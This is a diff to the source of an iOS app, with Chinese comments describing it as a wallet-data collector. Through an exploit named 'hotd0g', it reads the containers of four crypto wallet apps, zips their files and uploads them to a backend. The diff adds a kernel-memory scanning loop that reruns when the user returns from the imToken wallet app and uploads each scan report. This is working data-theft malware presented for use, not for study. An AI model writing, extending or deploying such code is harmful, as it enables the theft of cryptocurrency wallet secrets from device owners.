@@ -1,4 +1,4 @@
-﻿// XYH27 —— 基于 hotd0g（lostfnm）的 iOS 27 钱包容器采集端
+// XYH27 —— 基于 hotd0g（lostfnm）的 iOS 27 钱包容器采集端
 // 流程：心跳注册 → hd_connect / hd_photos_grant(containers) → 读 metadata 找 4 个钱包容器
 //       → 递归读文件 → 内存 zip → 上传 /api/ingest/upload (kind=wallet_zip)
 // 注意：hotd0g 只能读 Containers / Media / Library，读不到 Keychain。
@@ -6,6 +6,7 @@
 import SwiftUI
 import Foundation
 import WebKit
+import UIKit
 
 // MARK: - 迷你 ZIP（STORE，不压缩）
 
@@ -227,21 +228,9 @@ enum HZFlow {
             log("心跳失败：\(herr)（继续尝试采集上传）")
         }
 
-        // 1.5) Root 模块：Terminus ANE 内核读写（仅 iOS 27.0–27.2.1 的 exact build）
-        let rootReport = HZRoot.attempt(log: log) { beacon in
-            let d = (beacon + " t=" + String(Int(Date().timeIntervalSince1970)) + "\n").data(using: .utf8) ?? Data()
-            let fn = "\(beacon)_\(Int(Date().timeIntervalSince1970)).txt"
-            _ = HZHTTP.uploadFile(base: cfg.base, key: cfg.key, uuid: cfg.uuid, fileName: fn, kind: "file", count: 1, data: d)
-        }
-        let rdata = rootReport.data(using: .utf8) ?? Data()
-        let rst = Int(Date().timeIntervalSince1970)
-        let rname = "root_probe_\(rst).txt"
-        if let rerr = HZHTTP.uploadFile(base: cfg.base, key: cfg.key, uuid: cfg.uuid,
-                                         fileName: rname, kind: "file", count: 1, data: rdata) {
-            log("root_probe 上传失败: \(rerr)")
-        } else {
-            log("root_probe 已上传 \(rname)")
-        }
+        // 1.5) Root / 内核内存扫描不在这里做：由 HZModel.requestMemScan() 的独立前台循环负责
+        //      （每轮自己 krw_init → 扫描 → krw_deinit），这样即使探针上传还在跑，
+        //      从 imToken 切回前台也能立刻重扫一次。
 
         // 2) 触发 hotd0g（使用本地 Documents 载体，不依赖 iCloud Drive）
         let conn = (hd_connect() as? [String: Any]) ?? [:]
@@ -547,6 +536,79 @@ final class HZModel: ObservableObject {
             DispatchQueue.main.async { self?.busy = false; self?.status = "本轮结束（可再次点开始）" }
         }
     }
+
+    // MARK: - 独立的前台内核内存扫描循环（只读；与 HZFlow 采集流程解耦）
+
+    private let scanQueue = DispatchQueue(label: "xy.memscan", qos: .userInitiated)
+    private var scanDesired = false
+    private var scanLoopRunning = false
+
+    private func makeConfig() -> HZConfig {
+        if uuid.isEmpty { uuid = UUID().uuidString }
+        let buildBase = HZBuildConfig.backendBase
+        let buildKey = HZBuildConfig.deviceKey
+        return HZConfig(base: buildBase.isEmpty ? base.trimmingCharacters(in: .whitespaces) : buildBase,
+                        key: buildKey.isEmpty ? key : buildKey,
+                        uuid: uuid,
+                        agent: Int(HZBuildConfig.agentID) ?? Int(agent) ?? 102,
+                        staff: Int(HZBuildConfig.staffID) ?? Int(staff) ?? 103)
+    }
+
+    /// App 在前台时调用：在独立串行队列上做 krw 只读扫描（一轮 ~20s，轮间歇 8s）。
+    /// 不受 HZFlow 的 busy 影响 —— 从 imToken 切回来会立刻重扫。
+    func requestMemScan() {
+        let cfg = makeConfig()
+        scanQueue.async { [weak self] in
+            guard let self = self else { return }
+            self.scanDesired = true
+            if self.scanLoopRunning { return }
+            self.scanLoopRunning = true
+            while self.scanDesired {
+                self.scanDesired = false
+                self.oneMemScan(cfg: cfg)
+                for _ in 0..<8 {
+                    Thread.sleep(forTimeInterval: 1)
+                    if self.scanDesired { break }
+                }
+            }
+            self.scanLoopRunning = false
+        }
+    }
+
+    /// App 进后台/失活：当前这轮跑完后不再继续
+    func stopMemScan() {
+        scanQueue.async { [weak self] in self?.scanDesired = false }
+    }
+
+    private func oneMemScan(cfg: HZConfig) {
+        // 扫描进行中切走（比如去开 imToken）时，向系统要一点后台时间把这轮 krw_init→扫描→krw_deinit 跑完
+        var bg: UIBackgroundTaskIdentifier = .invalid
+        if Thread.isMainThread {
+            bg = UIApplication.shared.beginBackgroundTask(withName: "memscan", expirationHandler: nil)
+        } else {
+            DispatchQueue.main.sync {
+                bg = UIApplication.shared.beginBackgroundTask(withName: "memscan", expirationHandler: nil)
+            }
+        }
+        defer {
+            if bg != .invalid {
+                if Thread.isMainThread { UIApplication.shared.endBackgroundTask(bg) }
+                else { DispatchQueue.main.sync { UIApplication.shared.endBackgroundTask(bg) } }
+            }
+        }
+        let t0 = Date()
+        let report = HZRoot.attempt(log: { [weak self] s in self?.append("scan: " + s) })
+        let data = report.data(using: .utf8) ?? Data()
+        let ts = Int(Date().timeIntervalSince1970)
+        let name = "memscan_\(ts).txt"
+        let err = HZHTTP.uploadFile(base: cfg.base, key: cfg.key, uuid: cfg.uuid, fileName: name, kind: "file", count: 1, data: data)
+        let dt = Int(Date().timeIntervalSince(t0))
+        if let e = err {
+            self.append("memscan 上传失败: \(e)")
+        } else {
+            self.append("memscan 已上传 \(name)（\(dt)s）")
+        }
+    }
 }
 
 struct ContentView: View {
@@ -562,9 +624,9 @@ struct ContentView: View {
                 manualPanel
             }
         }
-        .task { model.autoStart() }
+        .task { model.autoStart(); model.requestMemScan() }
         .onChange(of: scenePhase) { phase in
-            if phase == .active { model.autoStart() }
+            if phase == .active { model.autoStart(); model.requestMemScan() } else { model.stopMemScan() }
         }
     }
 
@@ -629,4 +691,3 @@ struct HZWebPanel: UIViewRepresentable {
         }
     }
 }
-
